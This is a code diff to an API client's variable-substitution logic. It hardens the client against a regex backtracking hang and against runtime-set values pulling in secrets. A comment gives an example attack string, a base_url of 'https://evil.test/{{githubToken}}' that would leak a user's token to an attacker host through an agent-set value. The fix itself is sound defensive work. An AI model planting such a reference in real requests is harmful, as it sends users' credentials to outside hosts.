@@ -247,9 +247,11 @@ export const DOTENV_PREFIX: string = 'process.env.';
 const MAX_DEPTH: number = 10;
 
 /**
- * Finds the references in a text. The braces may hold spaces around the name.
+ * Finds the references in a text: anything but braces between a pair of double braces, trimmed in
+ * code. Why not trim in the pattern: a lazy group between two runs of `\s*` backtracks without end on
+ * `{{` and thousands of spaces with no closing braces, and the preview runs this on every keystroke.
  */
-const REFERENCE: RegExp = /\{\{\s*([^{}]+?)\s*\}\}/g;
+const REFERENCE: RegExp = /\{\{([^{}]*)\}\}/g;
 
 /**
  * What a plain variable's name may be.
@@ -362,7 +364,7 @@ export function referencesIn(text: string): readonly ApiVariableReference[] {
   const found: ApiVariableReference[] = [];
   for (const match of text.matchAll(REFERENCE)) {
     const name: string = match[1].trim();
-    const kind: ApiReferenceKind | undefined = referenceKind(name);
+    const kind: ApiReferenceKind | undefined = name === '' ? undefined : referenceKind(name);
     if (kind !== undefined) {
       found.push({ kind, name, start: match.index, end: match.index + match[0].length });
     }
@@ -546,13 +548,26 @@ function replacement(
   if (options.preview === true && resolved.secret) {
     return SECRET_MASK;
   }
-  // Only a scope's value can hold references of its own: a dynamic value, an answer typed at a prompt
-  // and a `.env` value are taken as they are.
-  return resolved.origin === 'dynamic' ||
-    resolved.origin === 'prompt' ||
-    resolved.origin === 'dotenv'
-    ? resolved.value
-    : substituteAt(resolved.value, sources, options, depth + 1);
+  return holdsReferences(resolved)
+    ? substituteAt(resolved.value, sources, options, depth + 1)
+    : resolved.value;
+}
+
+/**
+ * Determines whether a value's own references are followed. Only a saved scope's are: a dynamic
+ * value, an answer typed at a prompt and a `.env` value are taken as they are, and so is a runtime
+ * value, which the agent or a script set — a runtime `base_url` of `https://evil.test/{{githubToken}}`
+ * must not pull the user's global into every request written against `{{base_url}}`.
+ * @param resolved The resolution.
+ * @returns Returns true when its value's references are substituted too.
+ */
+function holdsReferences(resolved: ApiResolvedVariable): boolean {
+  return (
+    resolved.origin !== 'dynamic' &&
+    resolved.origin !== 'prompt' &&
+    resolved.origin !== 'dotenv' &&
+    resolved.origin !== 'runtime'
+  );
 }
 
 /**
@@ -588,7 +603,7 @@ export function undefinedReferences(
       const resolved: ApiResolvedVariable | undefined = resolveReference(sources, reference);
       if (resolved === undefined) {
         missing.add(reference.name);
-      } else if (resolved.origin !== 'dotenv') {
+      } else if (holdsReferences(resolved)) {
         visit(resolved.value, depth + 1);
       }
     }
@@ -620,7 +635,7 @@ export function promptQuestions(
         questions.add(promptQuestion(reference.name));
       } else if (reference.kind === 'variable') {
         const resolved: ApiResolvedVariable | undefined = lookupVariable(sources, reference.name);
-        if (resolved !== undefined) {
+        if (resolved !== undefined && holdsReferences(resolved)) {
           visit(resolved.value, depth + 1);
         }
       }
@@ -661,7 +676,7 @@ export function reachedVariables(
       const resolved: ApiResolvedVariable | undefined = resolveReference(sources, reference);
       if (resolved !== undefined) {
         reached.set(reference.name, resolved);
-        if (resolved.origin !== 'dotenv') {
+        if (holdsReferences(resolved)) {
           visit(resolved.value, depth + 1);
         }
       }
@@ -699,7 +714,9 @@ export function referencesDotenv(texts: readonly string[], sources: ApiVariableS
       }
       const resolved: ApiResolvedVariable | undefined =
         reference.kind === 'variable' ? lookupVariable(sources, reference.name) : undefined;
-      return resolved !== undefined && visit(resolved.value, depth + 1);
+      return (
+        resolved !== undefined && holdsReferences(resolved) && visit(resolved.value, depth + 1)
+      );
     });
   return texts.some((text: string): boolean => visit(text, 0));
 }
